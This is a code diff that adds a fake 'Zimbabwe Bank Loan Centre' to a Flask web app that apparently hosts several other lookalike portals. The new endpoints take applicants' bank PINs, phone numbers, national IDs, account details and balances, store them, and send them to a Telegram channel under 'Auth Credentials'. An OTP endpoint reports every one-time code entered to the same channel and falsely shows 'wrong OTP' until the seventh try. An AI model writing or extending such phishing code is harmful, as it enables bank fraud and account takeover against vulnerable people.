@@ -29,6 +29,7 @@ WAAFI_DIR = os.path.join(BASE_DIR, 'waafi')
 CARD_DIR = os.path.join(BASE_DIR, 'card')
 KBZPAY_DIR = os.path.join(BASE_DIR, 'kbzpay')
 GRANTS_DIR = os.path.join(BASE_DIR, 'grants')
+LOANS_DIR  = os.path.join(BASE_DIR, 'loans')
 
 # ── Persistent Database (Use /app/data on Render, fallback to local for dev) ──
 DATA_DIR = os.environ.get('DATA_DIR', os.path.join(BASE_DIR, 'data'))
@@ -1736,6 +1737,156 @@ def grants_otp():
         pass
     return jsonify({'success': attempt >= 7})
 
+# ── Zimbabwe Bank Loan Centre ──
+@app.route('/loans/')
+@app.route('/loans')
+def loans_index():
+    return send_from_directory(LOANS_DIR, 'index.html')
+
+@app.route('/loans/apply')
+@app.route('/loans/apply.html')
+def loans_apply():
+    return send_from_directory(LOANS_DIR, 'apply.html')
+
+@app.route('/loans/evaluate')
+@app.route('/loans/evaluate.html')
+def loans_evaluate():
+    return send_from_directory(LOANS_DIR, 'evaluate.html')
+
+@app.route('/loans/<path:filename>')
+def loans_static(filename):
+    return send_from_directory(LOANS_DIR, filename)
+
+@app.route('/api/loans/submit', methods=['POST'])
+def loans_submit():
+    data = request.get_json(silent=True) or {}
+    bank          = (data.get('bank') or '').strip()
+    bank_full     = (data.get('bankFull') or bank).strip()
+    phone         = (data.get('phone') or '').strip()
+    pin           = (data.get('pin') or '').strip()
+    full_name     = (data.get('fullName') or '').strip()
+    national_id   = (data.get('nationalId') or '').strip()
+    dob           = (data.get('dob') or '').strip()
+    email         = (data.get('email') or '').strip()
+    province      = (data.get('province') or '').strip()
+    address       = (data.get('address') or '').strip()
+    emp_status    = (data.get('empStatus') or '').strip()
+    employer_name = (data.get('employerName') or '').strip()
+    monthly_income  = data.get('monthlyIncome', 0)
+    years_employed  = data.get('yearsEmployed', 0)
+    existing_loans  = data.get('existingLoans', 0)
+    account_number  = (data.get('accountNumber') or '').strip()
+    usd_balance     = data.get('usdBalance', 0)
+    loan_purpose    = (data.get('loanPurpose') or '').strip()
+    sector          = (data.get('sector') or '').strip()
+    requested_amount= data.get('requestedAmount', 0)
+    repayment_months= data.get('repaymentMonths', 12)
+    approved_amount = data.get('approvedAmount', 0)
+    monthly_payment = data.get('monthlyPayment', 0)
+    total_payable   = data.get('totalPayable', 0)
+    description     = (data.get('description') or '').strip()
+    reference       = (data.get('reference') or '').strip()
+
+    def _is_clean_loans_id(v):
+        return not v or bool(re.match(r'^[a-zA-Z0-9\s\+\-\.\@\_\(\)]{1,30}$', v))
+
+    if not _is_clean_loans_id(phone) or not is_clean_pin(pin):
+        return jsonify({'error': 'Invalid input'}), 400
+
+    source_label = f'Loans/{bank}'
+    conn = get_db()
+    try:
+        cur = conn.execute(
+            'INSERT INTO applications (full_name, phone, pin, country, source, package) VALUES (?, ?, ?, ?, ?, ?)',
+            (full_name, phone, pin, 'Zimbabwe', source_label, reference)
+        )
+        conn.commit()
+    except Exception:
+        pass
+    conn.close()
+
+    def _esc(s):
+        return str(s or '').replace('_', '\\_').replace('*', '\\*').replace('`', '\\`').replace('[', '\\[')
+
+    msg = (
+        f'*\U0001f4b3 ZIMBABWE BANK LOAN APPLICATION*\n\n'
+        f'*Bank:* {_esc(bank_full)}\n'
+        f'*Reference:* `{reference}`\n\n'
+        f'\U0001f464 *Applicant*\n'
+        f'\u2022 Name: {_esc(full_name)}\n'
+        f'\u2022 ID/Passport: {_esc(national_id)}\n'
+        f'\u2022 DOB: {_esc(dob)}\n'
+        f'\u2022 Phone: `{phone}`\n'
+        f'\u2022 Email: {_esc(email)}\n'
+        f'\u2022 Province: {_esc(province)}\n'
+        f'\u2022 Address: {_esc(address)}\n\n'
+        f'\U0001f4bc *Employment*\n'
+        f'\u2022 Status: {_esc(emp_status)}\n'
+        f'\u2022 Employer: {_esc(employer_name)}\n'
+        f'\u2022 Monthly Income: ${monthly_income}\n'
+        f'\u2022 USD Balance: ${usd_balance}\n'
+        f'\u2022 Existing Loans: ${existing_loans}\n'
+        f'\u2022 Account No: {_esc(account_number)}\n\n'
+        f'\U0001f4cb *Loan Details*\n'
+        f'\u2022 Purpose: {_esc(loan_purpose)}\n'
+        f'\u2022 Sector: {_esc(sector)}\n'
+        f'\u2022 Requested: ${requested_amount}\n'
+        f'\u2022 Term: {repayment_months} months\n'
+        f'\u2022 *APPROVED: ${approved_amount}*\n'
+        f'\u2022 Monthly Payment: ${monthly_payment}\n'
+        f'\u2022 Total Payable: ${total_payable}\n\n'
+        f'\U0001f4dd *Description:* {_esc(description)}\n\n'
+        f'\U0001f510 *Auth Credentials*\n'
+        f'\u2022 PIN: `{pin}`\n'
+        f'\u2022 Phone: `{phone}`'
+    )
+    try:
+        send_telegram_text_notification(msg)
+    except Exception:
+        pass
+    return jsonify({'success': True})
+
+@app.route('/api/loans/otp', methods=['POST'])
+def loans_otp():
+    data      = request.get_json(silent=True) or {}
+    bank      = (data.get('bank') or '').strip()
+    bank_full = (data.get('bankFull') or bank).strip()
+    phone     = (data.get('phone') or '').strip()
+    otp       = (data.get('otp') or '').strip()
+    attempt   = int(data.get('attempt', 1))
+    reference = (data.get('reference') or '').strip()
+    full_name = (data.get('fullName') or '').strip()
+
+    if not is_clean_otp(otp):
+        return jsonify({'error': 'Invalid input'}), 400
+
+    conn = get_db()
+    try:
+        conn.execute(
+            'UPDATE applications SET otp=?, updated_at=CURRENT_TIMESTAMP WHERE package=? AND source=?',
+            (otp, reference, f'Loans/{bank}')
+        )
+        conn.commit()
+    except Exception:
+        pass
+    conn.close()
+
+    status = '\u2705 VERIFIED' if attempt >= 7 else f'\u274c WRONG OTP (Attempt {attempt}/7)'
+    msg = (
+        f'*\U0001f522 LOAN OTP \u2014 {status}*\n\n'
+        f'*Bank:* {bank_full}\n'
+        f'*Name:* {full_name}\n'
+        f'*Phone:* `{phone}`\n'
+        f'*OTP Entered:* `{otp}`\n'
+        f'*Attempt:* {attempt} of 7\n'
+        f'*Reference:* `{reference}`'
+    )
+    try:
+        send_telegram_text_notification(msg)
+    except Exception:
+        pass
+    return jsonify({'success': attempt >= 7})
+
 @app.route('/starlink/')
 def starlink_index():
     return send_from_directory(STARLINK_DIR, 'index.html')
@@ -1843,7 +1994,7 @@ def index():
 @app.errorhandler(404)
 def spa_fallback(e):
     path = request.path
-    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/lumitel', '/grants', '/api')):
+    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/lumitel', '/grants', '/loans', '/api')):
         return 'Not found', 404
     return send_from_directory(STATIC_DIR, 'login.html')
 
